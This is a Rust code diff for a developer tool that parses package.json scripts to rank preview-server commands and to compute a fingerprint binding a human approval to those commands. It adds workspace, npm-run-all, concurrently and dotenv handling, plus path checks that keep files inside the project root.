@@ -1321,8 +1321,8 @@ fn node_package_manager(root: &Path, is_windows: bool) -> &'static str {
     }
 }
 
-/// Splits a shell script body into top-level command segments on `&&`, `||`, `;`, or `|`
-/// while respecting single and double quotes.
+/// Splits a shell script body into top-level command segments on `&&`, `&` (background), `||`,
+/// `;`, or `|` while respecting single and double quotes and shell FD redirections (`2>&1`).
 fn split_script_segments(body: &str) -> Vec<String> {
     let mut segments = Vec::new();
     let mut current = String::new();
@@ -1362,14 +1362,26 @@ fn split_script_segments(body: &str) -> Vec<String> {
                     current.clear();
                     continue;
                 }
-                '&' if chars.peek() == Some(&'&') => {
-                    chars.next();
-                    let trimmed = current.trim();
-                    if !trimmed.is_empty() {
-                        segments.push(trimmed.to_owned());
+                '&' => {
+                    if chars.peek() == Some(&'&') {
+                        chars.next();
+                        let trimmed = current.trim();
+                        if !trimmed.is_empty() {
+                            segments.push(trimmed.to_owned());
+                        }
+                        current.clear();
+                        continue;
                     }
-                    current.clear();
-                    continue;
+                    let prev_is_redir = current.ends_with('>') || current.ends_with('<');
+                    let next_is_redir = chars.peek() == Some(&'>');
+                    if !prev_is_redir && !next_is_redir {
+                        let trimmed = current.trim();
+                        if !trimmed.is_empty() {
+                            segments.push(trimmed.to_owned());
+                        }
+                        current.clear();
+                        continue;
+                    }
                 }
                 '|' => {
                     if chars.peek() == Some(&'|') {
@@ -1394,12 +1406,28 @@ fn split_script_segments(body: &str) -> Vec<String> {
     segments
 }
 
-/// Extracts `(program_lowercase, args)` from one command segment, skipping leading `KEY=VAL`
-/// assignments and transparent env/exec wrappers (`env`, `cross-env`, `dotenv`, `npx`, `bunx`).
-fn parse_segment_command(segment: &str) -> Option<(String, Vec<String>)> {
+/// One parsed command segment, preserving the original program token (e.g. `./bin/dev.sh`) and
+/// any env files referenced by a leading `dotenv` wrapper.
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct ParsedSegment {
+    /// Lowercased basename without Windows launcher suffix (e.g. `"node"`, `"dev.sh"`).
+    prog: String,
+    /// Original program word as written in the script (e.g. `"./bin/dev.sh"`, `"./tools/serve.js"`).
+    raw_prog: String,
+    args: Vec<String>,
+    /// Env files loaded by `dotenv` / `dotenv-cli` wrappers in this segment (`".env"` by default,
+    /// or every `-e <file>` target).
+    dotenv_files: Vec<String>,
+}
+
+/// Extracts `(program_lowercase, original_program, args, dotenv_files)` from one command segment,
+/// skipping leading `KEY=VAL` assignments and transparent env/exec wrappers (`env`, `cross-env`,
+/// `dotenv`, `npx`, `pnpx`, `bunx`, `pnpm exec`).
+fn parse_segment_command(segment: &str) -> Option<ParsedSegment> {
     let words: Vec<String> = shlex::split(segment)
         .unwrap_or_else(|| segment.split_whitespace().map(str::to_owned).collect());
     let mut idx = 0;
+    let mut dotenv_files = Vec::new();
     while idx < words.len() {
         let w = words[idx].as_str();
         // Leading `KEY=VALUE` env assignment.
@@ -1427,13 +1455,33 @@ fn parse_segment_command(segment: &str) -> Option<(String, Vec<String>)> {
             }
             "dotenv" => {
                 idx += 1;
+                let mut explicit_env = false;
                 while idx < words.len() {
                     let arg = words[idx].as_str();
                     if arg == "--" {
                         idx += 1;
                         break;
                     }
-                    if matches!(arg, "-e" | "-v" | "-p" | "-c") {
+                    if arg == "-e" || arg == "--env" {
+                        if let Some(file) = words.get(idx + 1) {
+                            dotenv_files.push(file.clone());
+                            explicit_env = true;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if let Some(file) = arg
+                        .strip_prefix("-e=")
+                        .or_else(|| arg.strip_prefix("--env="))
+                    {
+                        if !file.is_empty() {
+                            dotenv_files.push(file.to_owned());
+                            explicit_env = true;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(arg, "-v" | "-p" | "-c") {
                         idx += 2;
                         continue;
                     }
@@ -1442,6 +1490,9 @@ fn parse_segment_command(segment: &str) -> Option<(String, Vec<String>)> {
                         continue;
                     }
                     break;
+                }
+                if !explicit_env {
+                    dotenv_files.push(".env".to_owned());
                 }
                 continue;
             }
@@ -1452,16 +1503,28 @@ fn parse_segment_command(segment: &str) -> Option<(String, Vec<String>)> {
                         idx += 1;
                         break;
                     }
+                    if matches!(words[idx].as_str(), "-p" | "--package" | "-c" | "--call") {
+                        idx += 2;
+                        continue;
+                    }
                     idx += 1;
                 }
                 continue;
             }
             "pnpm" | "yarn" | "npm" if words.get(idx + 1).map(String::as_str) == Some("exec") => {
                 idx += 2;
+                if words.get(idx).map(String::as_str) == Some("--") {
+                    idx += 1;
+                }
                 continue;
             }
             _ => {
-                return Some((prog, words[idx + 1..].to_vec()));
+                return Some(ParsedSegment {
+                    prog,
+                    raw_prog: w.to_owned(),
+                    args: words[idx + 1..].to_vec(),
+                    dotenv_files,
+                });
             }
         }
     }
@@ -1815,7 +1878,7 @@ fn classify_segment(prog: &str, args: &[String]) -> PreviewScriptClass {
             PreviewScriptClass::Watcher
         }
         "ts-node-dev" | "chokidar" | "onchange" | "watchexec" | "concurrently" | "npm-run-all"
-        | "run-p" => PreviewScriptClass::Watcher,
+        | "run-p" | "run-s" => PreviewScriptClass::Watcher,
         _ => {
             if has_watch_flag {
                 PreviewScriptClass::Watcher
@@ -1829,46 +1892,589 @@ fn classify_segment(prog: &str, args: &[String]) -> PreviewScriptClass {
     }
 }
 
+/// Glob matcher for `npm-run-all` / `run-p` / `run-s` / `concurrently npm:` script patterns
+/// (`*` matches characters other than `:`; `**` matches any characters including `:`).
+fn glob_match_script(pattern: &str, text: &str) -> bool {
+    if !pattern.contains('*') {
+        return pattern == text;
+    }
+    fn rec(p: &[u8], t: &[u8]) -> bool {
+        if p.is_empty() {
+            return t.is_empty();
+        }
+        if p.starts_with(b"**") {
+            let rest = &p[2..];
+            for i in 0..=t.len() {
+                if rec(rest, &t[i..]) {
+                    return true;
+                }
+            }
+            return false;
+        }
+        if p[0] == b'*' {
+            let rest = &p[1..];
+            for i in 0..=t.len() {
+                if i > 0 && t[i - 1] == b':' {
+                    break;
+                }
+                if rec(rest, &t[i..]) {
+                    return true;
+                }
+            }
+            return false;
+        }
+        !t.is_empty() && p[0] == t[0] && rec(&p[1..], &t[1..])
+    }
+    rec(pattern.as_bytes(), text.as_bytes())
+}
+
+/// Extracts command strings from `concurrently` arguments, skipping flags and flag values.
+fn extract_concurrently_commands(args: &[String]) -> Vec<String> {
+    const VALUE_FLAGS: &[&str] = &[
+        "-n",
+        "--names",
+        "-c",
+        "--prefix-colors",
+        "-p",
+        "--prefix",
+        "-t",
+        "--timestamp-format",
+        "-m",
+        "--max-processes",
+        "-l",
+        "--prefix-length",
+        "--restart-tries",
+        "--restart-after",
+        "--default-input-target",
+        "-s",
+        "--success",
+        "--cwd",
+        "--hide",
+        "--kill-signal",
+        "--name-separator",
+    ];
+    let mut cmds = Vec::new();
+    let mut i = 0;
+    let mut after_double_dash = false;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if !after_double_dash && tok == "--" {
+            after_double_dash = true;
+            i += 1;
+            continue;
+        }
+        if !after_double_dash && tok.starts_with('-') {
+            if tok.contains('=') {
+                i += 1;
+                continue;
+            }
+            if VALUE_FLAGS.contains(&tok) {
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        if !tok.trim().is_empty() {
+            cmds.push(tok.to_owned());
+        }
+        i += 1;
+    }
+    cmds
+}
+
+/// Extracts script names / glob patterns from `npm-run-all`, `run-p`, or `run-s` arguments.
+fn extract_npm_run_all_patterns(args: &[String]) -> Vec<String> {
+    const VALUE_FLAGS: &[&str] = &["--max-parallel", "--npm-path"];
+    let mut patterns = Vec::new();
+    let mut i = 0;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if tok == "--" {
+            break;
+        }
+        if tok.starts_with('-') {
+            if tok.contains('=') {
+                i += 1;
+                continue;
+            }
+            if VALUE_FLAGS.contains(&tok) {
+                i += 2;
+                continue;
+            }
+            i += 1;
+            continue;
+        }
+        // `npm-run-all` allows passing args inside a quoted pattern like `"dev:web -- --port 3000"`.
+        let name_part = tok.split_whitespace().next().unwrap_or("");
+        if !name_part.is_empty() {
+            patterns.push(name_part.to_owned());
+        }
+        i += 1;
+    }
+    patterns
+}
+
+fn read_pkg_scripts(dir: &Path) -> Option<serde_json::Map<String, Value>> {
+    std::fs::read(dir.join("package.json"))
+        .ok()
+        .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
+        .and_then(|v| v.get("scripts").and_then(Value::as_object).cloned())
+}
+
+fn read_pkg_name(dir: &Path) -> Option<String> {
+    std::fs::read(dir.join("package.json"))
+        .ok()
+        .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
+        .and_then(|v| v.get("name").and_then(Value::as_str).map(str::to_owned))
+}
+
+/// Resolves a workspace directory selector (`web`, `./apps/web`, `@scope/web`, `web...`) inside
+/// `root`. Returns the canonicalized directory path (strictly inside `root`) when it holds a
+/// `package.json`.
+fn resolve_workspace_dir(root: &Path, current_dir: &Path, selector: &str) -> Option<PathBuf> {
+    let mut sel = selector.trim();
+    if sel.is_empty() {
+        return None;
+    }
+    // Strip pnpm filter graph syntax (`web...`, `...web`, `^web`, `{./web}`).
+    if let Some(inner) = sel.strip_prefix('{').and_then(|s| s.strip_suffix('}')) {
+        sel = inner;
+    }
+    sel = sel.trim_start_matches("...").trim_end_matches("...");
+    sel = sel.trim_start_matches('^').trim_end_matches('^');
+    if sel.is_empty() {
+        return None;
+    }
+
+    let check_dir = |candidate: PathBuf| -> Option<PathBuf> {
+        let canon = std::fs::canonicalize(candidate).ok()?;
+        (canon.starts_with(root) && canon.is_dir() && canon.join("package.json").exists())
+            .then_some(canon)
+    };
+
+    if let Some(d) = check_dir(current_dir.join(sel)) {
+        return Some(d);
+    }
+    if let Some(d) = check_dir(root.join(sel)) {
+        return Some(d);
+    }
+
+    // Collect workspace candidate directories from `pnpm-workspace.yaml`, root `package.json`
+    // `workspaces`, and shallow common monorepo folders.
+    let mut candidate_dirs: Vec<PathBuf> = Vec::new();
+    let push_glob_or_dir = |pattern: &str, out: &mut Vec<PathBuf>| {
+        let pat = pattern
+            .trim()
+            .trim_start_matches("./")
+            .trim_end_matches('/');
+        if pat.is_empty() || pat.starts_with('!') {
+            return;
+        }
+        if let Some(prefix) = pat.strip_suffix("/*").or_else(|| pat.strip_suffix("/**")) {
+            let parent = root.join(prefix);
+            if let Ok(entries) = std::fs::read_dir(parent) {
+                for entry in entries.flatten().take(32) {
+                    if entry.file_type().is_ok_and(|t| t.is_dir()) {
+                        out.push(entry.path());
+                    }
+                }
+            }
+        } else if !pat.contains('*') {
+            out.push(root.join(pat));
+        }
+    };
+
+    if let Ok(raw) = std::fs::read_to_string(root.join("pnpm-workspace.yaml")) {
+        if let Ok(doc) = serde_yaml_ng::from_str::<serde_yaml_ng::Value>(&raw) {
+            if let Some(seq) = doc.get("packages").and_then(|v| v.as_sequence()) {
+                for item in seq {
+                    if let Some(s) = item.as_str() {
+                        push_glob_or_dir(s, &mut candidate_dirs);
+                    }
+                }
+            }
+        }
+    }
+    if let Ok(bytes) = std::fs::read(root.join("package.json")) {
+        if let Ok(pkg) = serde_json::from_slice::<Value>(&bytes) {
+            let arr = pkg["workspaces"]
+                .as_array()
+                .or_else(|| pkg["workspaces"]["packages"].as_array());
+            if let Some(ws) = arr {
+                for item in ws {
+                    if let Some(s) = item.as_str() {
+                        push_glob_or_dir(s, &mut candidate_dirs);
+                    }
+                }
+            }
+        }
+    }
+    for sub in ["apps", "packages", "services"] {
+        push_glob_or_dir(&format!("{sub}/*"), &mut candidate_dirs);
+    }
+    if let Ok(entries) = std::fs::read_dir(root) {
+        for entry in entries.flatten().take(32) {
+            if entry.file_type().is_ok_and(|t| t.is_dir()) {
+                candidate_dirs.push(entry.path());
+            }
+        }
+    }
+
+    let mut basename_match = None;
+    for dir in candidate_dirs {
+        let Some(canon) = check_dir(dir) else {
+            continue;
+        };
+        if read_pkg_name(&canon).as_deref() == Some(sel) {
+            return Some(canon);
+        }
+        if basename_match.is_none()
+            && canon.file_name().and_then(std::ffi::OsStr::to_str) == Some(sel)
+        {
+            basename_match = Some(canon);
+        }
+    }
+    basename_match
+}
+
+/// Parses a package-manager invocation (`npm`, `pnpm`, `yarn`, `bun`), resolving any workspace or
+/// directory flags (`--filter`, `-F`, `--prefix`, `-C`, `--dir`, `--cwd`, `-w`, `--workspace`,
+/// `yarn workspace <name>`) and returning `(target_dir, script_name)`.
+fn parse_pm_invocation(
+    prog: &str,
+    args: &[String],
+    root: &Path,
+    current_dir: &Path,
+) -> Option<(PathBuf, String)> {
+    let mut target_dir = current_dir.to_path_buf();
+    let mut i = 0;
+    while i < args.len() {
+        let tok = args[i].as_str();
+        if tok == "--" {
+            break;
+        }
+        match tok {
+            "--filter" | "-F" | "-w" | "--workspace" => {
+                if let Some(sel) = args.get(i + 1) {
+                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                        target_dir = dir;
+                    }
+                }
+                i += 2;
+                continue;
+            }
+            "--prefix" | "-C" | "--dir" | "--cwd" => {
+                if let Some(dir_arg) = args.get(i + 1) {
+                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, dir_arg) {
+                        target_dir = dir;
+                    }
+                }
+                i += 2;
+                continue;
+            }
+            "workspace" if prog == "yarn" => {
+                if let Some(sel) = args.get(i + 1) {
+                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                        target_dir = dir;
+                    }
+                }
+                i += 2;
+                continue;
+            }
+            "run" | "run-script" => {
+                i += 1;
+                while i < args.len() && args[i].starts_with('-') {
+                    if args[i] == "--" {
+                        break;
+                    }
+                    i += 1;
+                }
+                let script = args.get(i).filter(|s| !s.starts_with('-'))?;
+                return Some((target_dir, script.clone()));
+            }
+            _ if tok.starts_with("--filter=")
+                || tok.starts_with("-F=")
+                || tok.starts_with("--workspace=")
+                || tok.starts_with("-w=") =>
+            {
+                if let Some((_, sel)) = tok.split_once('=') {
+                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, sel) {
+                        target_dir = dir;
+                    }
+                }
+                i += 1;
+                continue;
+            }
+            _ if tok.starts_with("--prefix=")
+                || tok.starts_with("--dir=")
+                || tok.starts_with("--cwd=") =>
+            {
+                if let Some((_, dir_arg)) = tok.split_once('=') {
+                    if let Some(dir) = resolve_workspace_dir(root, &target_dir, dir_arg) {
+                        target_dir = dir;
+                    }
+                }
+                i += 1;
+                continue;
+            }
+            _ if tok.starts_with('-') => {
+                i += 1;
+                continue;
+            }
+            // Built-in non-script subcommands that do not invoke a `package.json` script.
+            "install" | "i" | "add" | "remove" | "rm" | "uninstall" | "ci" | "exec" | "dlx"
+            | "create" | "init" | "publish" | "pack" | "audit" | "outdated" | "update" | "up"
+            | "config" | "login" | "logout" | "whoami" | "info" | "view" | "list" | "ls"
+            | "why" | "link" | "unlink" | "prune" | "dedupe" | "cache" | "store" | "help" => {
+                return None;
+            }
+            _ => {
+                return Some((target_dir, tok.to_owned()));
+            }
+        }
+    }
+    None
+}
+
+/// Resolves a `cd <dir>` target relative to `current_dir`, constrained within `root`.
+fn resolve_cd_dir(root: &Path, current_dir: &Path, args: &[String]) -> Option<PathBuf> {
+    let target = args.iter().find(|a| !a.starts_with('-'))?;
+    let canon = std::fs::canonicalize(current_dir.join(target)).ok()?;
+    (canon.starts_with(root) && canon.is_dir()).then_some(canon)
+}
+
+/// Extracts `yarnPath` from `.yarnrc.yml` (YAML) or `.yarnrc` (classic `yarn-path "..."`).
+fn extract_yarn_path(dir: &Path) -> Option<String> {
+    if let Ok(raw) = std::fs::read_to_string(dir.join(".yarnrc.yml")) {
+        if let Ok(doc) = serde_yaml_ng::from_str::<serde_yaml_ng::Value>(&raw) {
+            if let Some(p) = doc.get("yarnPath").and_then(|v| v.as_str()) {
+                let trimmed = p.trim();
+                if !trimmed.is_empty() {
+                    return Some(trimmed.to_owned());
+                }
+            }
+        }
+        for line in raw.lines() {
+            if let Some(rest) = line.trim().strip_prefix("yarnPath:") {
+                let cleaned = rest.trim().trim_matches(['"', '\'']);
+                if !cleaned.is_empty() {
+                    return Some(cleaned.to_owned());
+                }
+            }
+        }
+    }
+    if let Ok(raw) = std::fs::read_to_string(dir.join(".yarnrc")) {
+        for line in raw.lines() {
+            let trimmed = line.trim();
+            if let Some(rest) = trimmed.strip_prefix("yarn-path") {
+                let cleaned = rest.trim().trim_matches(['"', '\'']);
+                if !cleaned.is_empty() {
+                    return Some(cleaned.to_owned());
+                }
+            }
+        }
+    }
+    None
+}
+
+fn merge_script_class(best: PreviewScriptClass, next: PreviewScriptClass) -> PreviewScriptClass {
+    match next {
+        PreviewScriptClass::Disqualified => best,
+        PreviewScriptClass::Watcher => {
+            if best == PreviewScriptClass::Disqualified {
+                PreviewScriptClass::Watcher
+            } else {
+                best
+            }
+        }
+        PreviewScriptClass::Server {
+            requires_build,
+            is_ui_framework_server,
+        } => match best {
+            PreviewScriptClass::Server {
+                requires_build: cur_req,
+                is_ui_framework_server: cur_ui,
+            } => PreviewScriptClass::Server {
+                requires_build: cur_req && requires_build,
+                is_ui_framework_server: cur_ui || is_ui_framework_server,
+            },
+            _ => PreviewScriptClass::Server {
+                requires_build,
+                is_ui_framework_server,
+            },
+        },
+    }
+}
+
 fn classify_preview_script(body: &str) -> PreviewScriptClass {
+    classify_preview_script_inner(None, None, body, 0, &mut std::collections::HashSet::new())
+}
+
+fn classify_preview_script_in_root(root: &Path, body: &str) -> PreviewScriptClass {
+    classify_preview_script_inner(
+        Some(root),
+        Some(root),
+        body,
+        0,
+        &mut std::collections::HashSet::new(),
+    )
+}
+
+fn classify_preview_script_inner(
+    root: Option<&Path>,
+    current_dir: Option<&Path>,
+    body: &str,
+    depth: usize,
+    visited: &mut std::collections::HashSet<(PathBuf, String)>,
+) -> PreviewScriptClass {
+    use tamma_core::check_definitions as defs;
     let trimmed = body.trim();
-    if trimmed.is_empty() {
+    if trimmed.is_empty() || depth > 4 {
         return PreviewScriptClass::Disqualified;
     }
     let segments = split_script_segments(trimmed);
     if segments.is_empty() {
         return PreviewScriptClass::Disqualified;
     }
+    let mut cur_dir = current_dir.map(Path::to_path_buf);
     let mut best = PreviewScriptClass::Disqualified;
+
     for seg in segments {
-        let Some((prog, args)) = parse_segment_command(&seg) else {
+        let Some(parsed) = parse_segment_command(&seg) else {
             continue;
         };
-        match classify_segment(&prog, &args) {
-            PreviewScriptClass::Disqualified => {}
-            PreviewScriptClass::Watcher => {
-                if best == PreviewScriptClass::Disqualified {
-                    best = PreviewScriptClass::Watcher;
+        if parsed.prog == "cd" {
+            if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
+                if let Some(next_dir) = resolve_cd_dir(r, cd_cur, &parsed.args) {
+                    cur_dir = Some(next_dir);
                 }
             }
-            PreviewScriptClass::Server {
-                requires_build,
-                is_ui_framework_server,
-            } => {
-                best = match best {
-                    PreviewScriptClass::Server {
-                        requires_build: cur_req,
-                        is_ui_framework_server: cur_ui,
-                    } => PreviewScriptClass::Server {
-                        requires_build: cur_req && requires_build,
-                        is_ui_framework_server: cur_ui || is_ui_framework_server,
-                    },
-                    _ => PreviewScriptClass::Server {
-                        requires_build,
-                        is_ui_framework_server,
-                    },
-                };
+            continue;
+        }
+
+        // Resolve workspace / nested package-manager script invocations (`pnpm --filter web dev`,
+        // `cd web && npm run dev`, `npm --prefix web run dev`) so a UI workspace dev script ranks
+        // as a UI dev server rather than a generic server.
+        if defs::PACKAGE_MANAGERS.contains(&parsed.prog.as_str()) {
+            if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
+                if let Some((target_dir, script_name)) =
+                    parse_pm_invocation(&parsed.prog, &parsed.args, r, cd_cur)
+                {
+                    if visited.insert((target_dir.clone(), script_name.clone())) {
+                        let target_has_ui =
+                            target_dir != r && detect_project_ui(&target_dir).has_ui;
+                        if let Some(scripts) = read_pkg_scripts(&target_dir) {
+                            if let Some(sub_body) =
+                                scripts.get(&script_name).and_then(Value::as_str)
+                            {
+                                let mut sub_class = classify_preview_script_inner(
+                                    Some(r),
+                                    Some(&target_dir),
+                                    sub_body,
+                                    depth + 1,
+                                    visited,
+                                );
+                                if target_has_ui {
+                                    if let PreviewScriptClass::Server {
+                                        requires_build: false,
+                                        is_ui_framework_server,
+                                    } = &mut sub_class
+                                    {
+                                        *is_ui_framework_server = true;
+                                    }
+                                }
+                                best = merge_script_class(best, sub_class);
+                                continue;
+                            }
+                        }
+                    }
+                }
             }
         }
+
+        // Resolve `npm-run-all`, `run-p`, `run-s` script targets (including globs like `dev:*`).
+        if matches!(parsed.prog.as_str(), "npm-run-all" | "run-p" | "run-s") {
+            if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
+                if let Some(scripts) = read_pkg_scripts(cd_cur) {
+                    let mut matched_any = false;
+                    for pattern in extract_npm_run_all_patterns(&parsed.args) {
+                        for (name, val) in &scripts {
+                            if glob_match_script(&pattern, name) {
+                                if let Some(sub_body) = val.as_str() {
+                                    matched_any = true;
+                                    if visited.insert((cd_cur.to_path_buf(), name.clone())) {
+                                        let sub_class = classify_preview_script_inner(
+                                            Some(r),
+                                            Some(cd_cur),
+                                            sub_body,
+                                            depth + 1,
+                                            visited,
+                                        );
+                                        best = merge_script_class(best, sub_class);
+                                    }
+                                }
+                            }
+                        }
+                    }
+                    if matched_any {
+                        continue;
+                    }
+                }
+            }
+        }
+
+        // Resolve `concurrently` quoted commands and `npm:<script>` shorthands.
+        if parsed.prog == "concurrently" {
+            let sub_cmds = extract_concurrently_commands(&parsed.args);
+            let mut resolved_any = false;
+            for sub in sub_cmds {
+                if let Some((prefix, rest)) = sub.split_once(':') {
+                    if defs::PACKAGE_MANAGERS.contains(&prefix) {
+                        if let (Some(r), Some(cd_cur)) = (root, cur_dir.as_deref()) {
+                            if let Some(scripts) = read_pkg_scripts(cd_cur) {
+                                for (name, val) in &scripts {
+                                    if glob_match_script(rest, name) {
+                                        if let Some(sub_body) = val.as_str() {
+                                            resolved_any = true;
+                                            if visited.insert((cd_cur.to_path_buf(), name.clone()))
+                                            {
+                                                let sub_class = classify_preview_script_inner(
+                                                    Some(r),
+                                                    Some(cd_cur),
+                                                    sub_body,
+                                                    depth + 1,
+                                                    visited,
+                                                );
+                                                best = merge_script_class(best, sub_class);
+                                            }
+                                        }
+                                    }
+                                }
+                                continue;
+                            }
+                        }
+                    }
+                }
+                let sub_class = classify_preview_script_inner(
+                    root,
+                    cur_dir.as_deref(),
+                    &sub,
+                    depth + 1,
+                    visited,
+                );
+                if sub_class != PreviewScriptClass::Disqualified {
+                    resolved_any = true;
+                }
+                best = merge_script_class(best, sub_class);
+            }
+            if resolved_any {
+                continue;
+            }
+        }
+
+        let seg_class = classify_segment(&parsed.prog, &parsed.args);
+        best = merge_script_class(best, seg_class);
     }
     best
 }
@@ -1878,8 +2484,8 @@ fn classify_preview_script(body: &str) -> PreviewScriptClass {
 ///
 /// Filters out non-serving scripts (placeholders, test/lint runners, compiler/build watchers),
 /// prefers `preview` when built static output exists, prefers UI framework dev servers (`vite`,
-/// `next`, `vue-cli-service serve`, etc.) over generic `start` when unbuilt, and prefers plain
-/// `start`/`preview` servers over file watchers.
+/// `next`, `vue-cli-service serve`, workspace UI scripts, etc.) over generic `start` when unbuilt,
+/// and prefers plain `start`/`preview` servers over file watchers.
 fn detect_preview_candidates(inspect_root: Option<&Path>) -> Vec<DetectedPreviewCandidate> {
     detect_preview_candidates_for_platform(inspect_root, cfg!(windows))
 }
@@ -1929,7 +2535,7 @@ fn detect_preview_candidates_for_platform(
         else {
             continue;
         };
-        let class = classify_preview_script(body);
+        let class = classify_preview_script_in_root(&root, body);
         let rank = match class {
             PreviewScriptClass::Disqualified => continue,
             PreviewScriptClass::Server {
@@ -1948,9 +2554,9 @@ fn detect_preview_candidates_for_platform(
                     // qualify as a fallback after servers that work without a pre-build.
                     (2, 0)
                 } else if is_ui_framework_server {
-                    // Front-end UI dev servers (Vite, Next, Vue CLI, Webpack Dev Server, etc.)
-                    // outrank a generic `start` script when unbuilt so we check the UI rather than
-                    // an API-only `node server.js`.
+                    // Front-end UI dev servers (Vite, Next, Vue CLI, Webpack Dev Server, workspace
+                    // UI scripts, etc.) outrank a generic `start` script when unbuilt so we check
+                    // the UI rather than an API-only `node server.js`.
                     match script_name {
                         "dev" => (0, 0),
                         "serve" => (0, 1),
@@ -1997,56 +2603,50 @@ fn unconfirmed_preview_command_level() -> u8 {
         .map_or(crate::governance::ALWAYS_HUMAN, |a| a.level)
 }
 
-/// Collects project-relative files referenced by a shell script body (running
-/// `parse_segment_command` on every segment, handling both direct arguments and `--flag=path`
-/// forms as well as Node extension-less entrypoints like `node scripts/server`).
-fn collect_script_body_files(
+/// Normalizes a candidate project-relative path (relative to `base_dir`) into a `/`-separated
+/// path relative to `root`, refusing any path that escapes `root`. When `must_exist` is false
+/// (used for files like `.env` or `yarnPath` whose creation after approval must also invalidate
+/// the fingerprint), lexical normalization is checked against `root`.
+fn relative_path_in_root(
     root: &Path,
-    body: &str,
-    out: &mut std::collections::BTreeSet<String>,
-) {
-    use tamma_core::check_definitions as defs;
-    let try_add_candidate = |candidate: &str, out: &mut std::collections::BTreeSet<String>| {
-        if candidate.is_empty() || candidate.starts_with('-') || Path::new(candidate).is_absolute()
-        {
-            return;
+    base_dir: &Path,
+    raw: &str,
+    must_exist: bool,
+) -> Option<String> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || Path::new(trimmed).is_absolute() {
+        return None;
+    }
+    let joined = base_dir.join(trimmed);
+    if let Ok(canon) = std::fs::canonicalize(&joined) {
+        if canon.starts_with(root) && (!must_exist || canon.is_file()) {
+            let rel = canon.strip_prefix(root).ok()?;
+            return Some(rel.to_string_lossy().replace('\\', "/"));
         }
-        let cleaned = candidate.trim_start_matches("./").replace('\\', "/");
-        if std::fs::canonicalize(root.join(&cleaned))
-            .is_ok_and(|p| p.starts_with(root) && p.is_file())
-        {
-            out.insert(cleaned);
-            return;
-        }
-        // Node/TS entrypoints are often passed without an extension (`node scripts/server`).
-        for ext in [".js", ".mjs", ".cjs", ".ts", ".mts", ".cts"] {
-            let with_ext = format!("{cleaned}{ext}");
-            if std::fs::canonicalize(root.join(&with_ext))
-                .is_ok_and(|p| p.starts_with(root) && p.is_file())
-            {
-                out.insert(with_ext);
+        return None;
+    }
+    if must_exist {
+        return None;
+    }
+    // Lexical normalization for not-yet-existing files (e.g. `.env` created after approval).
+    let mut normalized = PathBuf::new();
+    for comp in joined.components() {
+        match comp {
+            std::path::Component::CurDir => {}
+            std::path::Component::ParentDir => {
+                if !normalized.pop() {
+                    return None;
+                }
             }
-        }
-    };
-
-    for seg in split_script_segments(body) {
-        let Some((prog, args)) = parse_segment_command(&seg) else {
-            continue;
-        };
-        let mut tokens = Vec::with_capacity(args.len() + 1);
-        tokens.push(prog);
-        tokens.extend(args.iter().cloned());
-        for named in defs::named_files(root, &tokens) {
-            out.insert(named);
-        }
-        for tok in &tokens {
-            if let Some((_, val)) = tok.split_once('=') {
-                try_add_candidate(val, out);
-            } else {
-                try_add_candidate(tok, out);
-            }
+            other => normalized.push(other.as_os_str()),
         }
     }
+    if !normalized.starts_with(root) {
+        return None;
+    }
+    let rel = normalized.strip_prefix(root).ok()?;
+    let s = rel.to_string_lossy().replace('\\', "/");
+    (!s.is_empty()).then_some(s)
 }
 
 /// Hashes one file or symlink path into `h`. For symlinks, records BOTH the symlink target path
@@ -2122,18 +2722,26 @@ fn hash_fingerprint_path(h: &mut sha2::Sha256, label: &str, path: &Path, is_pack
     }
 }
 
-/// Computes a deterministic SHA-256 fingerprint binding a preview-command approval to:
+/// Computes a deterministic SHA-256 fingerprint binding a preview-command approval to what
+/// decides the command:
 /// - the exact `argv` list;
-/// - manifest/definition files (`package.json`, `pnpm-workspace.yaml`, lockfiles, `.npmrc`,
-///   `.yarnrc*`, `pnpmfile*`, `bunfig.toml`, and user-level `~/.npmrc` since `HOME` is passed to
-///   the preview process);
-/// - files referenced by each candidate `package.json` script body (including `pre`/`post` hooks)
-///   and common front-end/build tool configs (`vite.config.*`, `next.config.*`, `webpack.config.*`,
-///   `rollup.config.*`, etc.);
+/// - package-manager configs and lockfiles (`package.json`, `pnpm-workspace.yaml`, lockfiles,
+///   `.npmrc`, `.yarnrc`, `.yarnrc.yml` + its `yarnPath` release bundle, `.pnp.cjs`/`.pnp.mjs`,
+///   `pnpmfile*`, `bunfig.toml`, and user-level `$HOME/.npmrc` since `HOME` is passed through);
+/// - workspace `package.json` files reached via `pnpm --filter`, `cd <dir> && ...`,
+///   `npm --prefix`/`-w`, `yarn --cwd`/`workspace`, or `bun --cwd`/`--filter`, including `pre`
+///   and `post` hooks of both top-level and nested scripts;
+/// - scripts invoked via `concurrently`, `npm-run-all`, `run-p`, or `run-s` (including globs such
+///   as `dev:*`);
+/// - direct project program paths executed as the program (e.g. `./bin/dev.sh`,
+///   `npx ./tools/serve.js`) and `dotenv` env files (`dotenv -- ...` -> `.env`,
+///   `dotenv -e <file> -- ...`);
 /// - both symlink target paths and resolved contents for any symlinked files.
 ///
-/// Accepted limit: individual files inside `node_modules/` are not hashed directly (dependency
-/// resolution is anchored via lockfile and package-manager config fingerprints instead).
+/// Deliberately NOT covered (Option B): application source files (e.g. `server.js`, transitive
+/// `require`/`import` targets), framework/bundler build configs (e.g. `vite.config.*`,
+/// `postcss.config.*`, `tsconfig.json`), and individual `node_modules/` contents. The consent
+/// prompt states this boundary explicitly.
 fn preview_commands_fingerprint(inspect_root: Option<&Path>, commands: &[Vec<String>]) -> String {
     let home = tamma_core::tool_path::var_os("HOME")
         .or_else(|| tamma_core::tool_path::var_os("USERPROFILE"))
